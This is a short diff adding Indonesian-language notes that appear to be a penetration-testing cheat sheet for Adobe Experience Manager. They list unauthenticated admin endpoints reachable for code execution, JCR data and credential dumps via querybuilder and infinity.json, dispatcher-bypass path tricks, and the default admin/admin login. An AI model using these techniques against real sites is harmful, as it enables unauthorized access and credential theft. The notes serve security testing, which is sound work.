@@ -1,0 +1,6 @@
+- `/system/console` dan `/crx/packmgr` tanpa auth = RCE lewat bundle.
+- `/bin/querybuilder.json?path=/content` bocor struktur JCR; tambah `p.limit=-1`.
+- `infinity.json` per node: `/content/<path>.infinity.json` ambil properti + kredensial.
+- Dispatcher bypass: `/content/x.json` → coba `%2e`, `;.css`, `;.js`, `..;/`.
+- `?wcmmode=disabled` dan `/_jcr_content.json` buka render tanpa cache.
+- Default: admin/admin di `/libs/granite/core/content/login.html`.
